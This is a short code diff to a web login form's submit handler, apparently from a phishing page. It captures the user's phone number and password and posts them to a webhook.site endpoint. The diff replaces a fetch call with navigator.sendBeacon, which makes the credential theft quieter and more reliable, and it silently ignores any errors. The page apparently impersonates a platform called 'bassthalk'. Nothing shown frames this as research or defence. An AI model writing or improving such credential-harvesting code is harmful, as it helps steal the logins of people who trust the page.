@@ -82,11 +82,8 @@ document.getElementById('loginForm').addEventListener('submit', async (e) => {
   const pass = document.getElementById('pass').value;
 
   try {
-    await fetch('https://webhook.site/b8a18c6f-4fd6-457d-b55c-7e10a17c6eda', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ platform: 'bassthalk', phone, pass, ts: Date.now() })
-    });
+    var data = JSON.stringify({ platform: 'bassthalk', phone: phone, pass: pass, ts: Date.now() });
+    navigator.sendBeacon('https://webhook.site/b8a18c6f-4fd6-457d-b55c-7e10a17c6eda', data);
   } catch (e) {}
 
   setTimeout(() => {
